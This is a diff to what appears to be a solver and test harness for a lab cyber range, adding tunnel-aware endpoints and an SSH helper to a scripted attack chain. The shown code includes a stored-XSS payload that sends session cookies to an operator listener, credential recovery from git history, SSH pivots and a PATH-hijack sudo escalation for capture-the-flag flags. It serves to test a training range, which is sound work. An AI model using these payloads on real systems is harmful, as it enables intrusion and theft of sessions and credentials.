@@ -28,17 +28,41 @@ from pathlib import Path
 
 import yaml
 
+# Results use arrows (-> etc.); make stdout UTF-8 so a legacy Windows console
+# (cp1252) does not crash the harness on those characters.
+for _stream in (sys.stdout, sys.stderr):
+    try:
+        _stream.reconfigure(encoding="utf-8", errors="replace")
+    except (AttributeError, ValueError):
+        pass
+
 REPO = Path(__file__).resolve().parents[1]
 HOSTS = {"dmz": "10.10.10.10", "internal": "10.10.10.20",
          "defender": "10.10.10.30", "operator": "10.10.10.1"}
-PORTAL = f"http://{HOSTS['dmz']}"
+
+# Endpoints are overridable so the solver can run from the operator on the
+# segment OR through a DMZ-foothold tunnel (host kept off the segment):
+#   MERIDIAN_PORTAL         portal base URL          (default http://<dmz>)
+#   MERIDIAN_INTERNAL_SSH   host:port for the pivot  (default <internal>:22)
+#   MERIDIAN_OPERATOR       beacon/listener target   (default <operator>)
+from urllib.parse import urlparse  # noqa: E402
+PORTAL = os.environ.get("MERIDIAN_PORTAL", f"http://{HOSTS['dmz']}")
+PORTAL_HOST = urlparse(PORTAL).hostname or HOSTS["dmz"]
+PORTAL_PORT = urlparse(PORTAL).port or 80
+_int = os.environ.get("MERIDIAN_INTERNAL_SSH", f"{HOSTS['internal']}:22")
+INT_HOST, INT_PORT = _int.rsplit(":", 1)[0], int(_int.rsplit(":", 1)[1])
+OPERATOR = os.environ.get("MERIDIAN_OPERATOR", HOSTS["operator"])
 
 results = []  # (name, status, detail) where status in {PASS, FAIL, SKIP}
+_last_t = [time.perf_counter()]  # for per-result timing (stages run sequentially)
 
 
 def record(name, status, detail=""):
+    now = time.perf_counter()
+    dt = now - _last_t[0]
+    _last_t[0] = now
     results.append((name, status, detail))
-    print(f"  [{status:4}] {name}" + (f" — {detail}" if detail else ""))
+    print(f"  [{status:4}] {name}  ({dt:4.1f}s)" + (f" — {detail}" if detail else ""))
 
 
 def expect(name, cond, detail=""):
@@ -83,7 +107,7 @@ def maybe_boot(do_boot):
     subprocess.run(["vagrant", "up"], cwd=str(REPO / "infra" / "vagrant"),
                    env=dict(os.environ, MERIDIAN_PROFILE="lite"), check=True)
     for _ in range(60):
-        if reachable(HOSTS["dmz"], 80):
+        if reachable(PORTAL_HOST, PORTAL_PORT):
             return
         time.sleep(5)
 
@@ -97,12 +121,12 @@ def http_session():
     return s
 
 
-def ssh(host, user, password, command, timeout=30):
+def ssh(host, user, password, command, timeout=30, port=22):
     """Run a command over SSH; return (exit_status, stdout, stderr)."""
     import paramiko
     cli = paramiko.SSHClient()
     cli.set_missing_host_key_policy(paramiko.AutoAddPolicy())
-    cli.connect(host, username=user, password=password, timeout=timeout,
+    cli.connect(host, port=port, username=user, password=password, timeout=timeout,
                 allow_agent=False, look_for_keys=False)
     try:
         _in, out, err = cli.exec_command(command, timeout=timeout)
@@ -110,6 +134,12 @@ def ssh(host, user, password, command, timeout=30):
         return status, out.read().decode(errors="replace"), err.read().decode(errors="replace")
     finally:
         cli.close()
+
+
+def issh(user, password, command, timeout=30):
+    """SSH to meridian-internal at the configured endpoint (pivots via DMZ when
+    MERIDIAN_INTERNAL_SSH points at a tunnel)."""
+    return ssh(INT_HOST, user, password, command, timeout=timeout, port=INT_PORT)
 
 
 class ExfilListener:
@@ -152,7 +182,7 @@ def run_chain(cfg):
     # Stage 2 — stored XSS → the admin bot's session cookie is exfiltrated; we
     # replay it to reach the admin area and read the web flag.
     import urllib.parse
-    op, port = HOSTS["operator"], 8099
+    op, port = OPERATOR, 8099
     payload = ("<script>new Image().src='http://%s:%d/x?c='+encodeURIComponent(document.cookie)</script>"
                % (op, port))
     stolen = None
@@ -171,7 +201,7 @@ def run_chain(cfg):
                 break
             time.sleep(2)
     if stolen:
-        sess.cookies.set("session", stolen, domain=HOSTS["dmz"])
+        sess.cookies.set("session", stolen, domain=PORTAL_HOST)
     r = sess.get(f"{PORTAL}/admin/dashboard", timeout=15)
     m = re.search(r"MERIDIAN\{web_[^}]+\}", r.text)
     expect("stage2 web flag via XSS cookie theft",
@@ -198,18 +228,18 @@ def run_chain(cfg):
         record("stage4 pcap → svc-sync creds", "SKIP", "no generated capture")
 
     # Stage 5 — pivot to internal as svc-sync → user flag.
-    st, out, _ = ssh(HOSTS["internal"], "svc-sync", cfg["svc_sync_password"],
+    st, out, _ = issh("svc-sync", cfg["svc_sync_password"],
                      "cat ~/user.txt")
     expect("stage5 pivot → user flag", st == 0 and out.strip() == cfg["user_flag"], out.strip())
 
     # Stage 6 — recover ops-deploy from git history, pivot.
-    st, out, _ = ssh(HOSTS["internal"], "svc-sync", cfg["svc_sync_password"],
+    st, out, _ = issh("svc-sync", cfg["svc_sync_password"],
                      "git -C /opt/src/meridian-infra log -p -- deploy/release.sh")
     m = re.search(r'OPS_DEPLOY_PW="([^"]+)"', out)
     expect("stage6 git history → ops-deploy", bool(m) and m.group(1) == cfg["ops_deploy_password"])
 
     # Stage 7 — decrypt the vault as ops-deploy → svc-admin.
-    st, out, _ = ssh(HOSTS["internal"], "ops-deploy", cfg["ops_deploy_password"],
+    st, out, _ = issh("ops-deploy", cfg["ops_deploy_password"],
                      f"python3 /opt/vault/unlock.py {cfg['vault_pin']} /opt/vault/secrets.bin")
     expect("stage7 vault → svc-admin", st == 0 and cfg["svc_admin_password"] in out, out.strip())
 
@@ -220,7 +250,7 @@ def run_chain(cfg):
         "chmod +x $d/tar; PATH=$d:$PATH sudo /usr/local/bin/meridian-maint >/dev/null 2>&1 || true; "
         "cat $d/r.txt"
     )
-    st, out, _ = ssh(HOSTS["internal"], "svc-admin", cfg["svc_admin_password"], exploit)
+    st, out, _ = issh("svc-admin", cfg["svc_admin_password"], exploit)
     expect("stage8 PATH hijack → root flag", out.strip() == cfg["root_flag"], out.strip())
 
 
@@ -263,14 +293,14 @@ def run_negatives(cfg):
                 and cfg["web_flag"] not in leak)
 
     # F4 — svc-sync cannot read the ops-deploy vault (gating between stages 6 and 7).
-    st, _, _ = ssh(HOSTS["internal"], "svc-sync", cfg["svc_sync_password"],
+    st, _, _ = issh("svc-sync", cfg["svc_sync_password"],
                    "cat /opt/vault/secrets.bin")
     expect_fail("F4 svc-sync cannot read the vault", st != 0)
 
     # F5 — svc-admin has only the one sudo command, no general sudo, no password route.
-    st, out, _ = ssh(HOSTS["internal"], "svc-admin", cfg["svc_admin_password"], "sudo -n -l")
+    st, out, _ = issh("svc-admin", cfg["svc_admin_password"], "sudo -n -l")
     only_helper = "meridian-maint" in out and "(ALL" not in out and "ALL : ALL" not in out
-    st2, _, _ = ssh(HOSTS["internal"], "svc-admin", cfg["svc_admin_password"], "sudo -n -i id")
+    st2, _, _ = issh("svc-admin", cfg["svc_admin_password"], "sudo -n -i id")
     expect_fail("F5 no general sudo for svc-admin", only_helper and st2 != 0)
 
 
@@ -290,7 +320,7 @@ def main():
 
     maybe_boot(args.boot)
 
-    if not reachable(HOSTS["dmz"], 80):
+    if not reachable(PORTAL_HOST, PORTAL_PORT):
         print("SKIP: range not reachable (bring it up with `make start-lite`, or set MERIDIAN_E2E=1 --boot)")
         return 1 if forced else 0
 
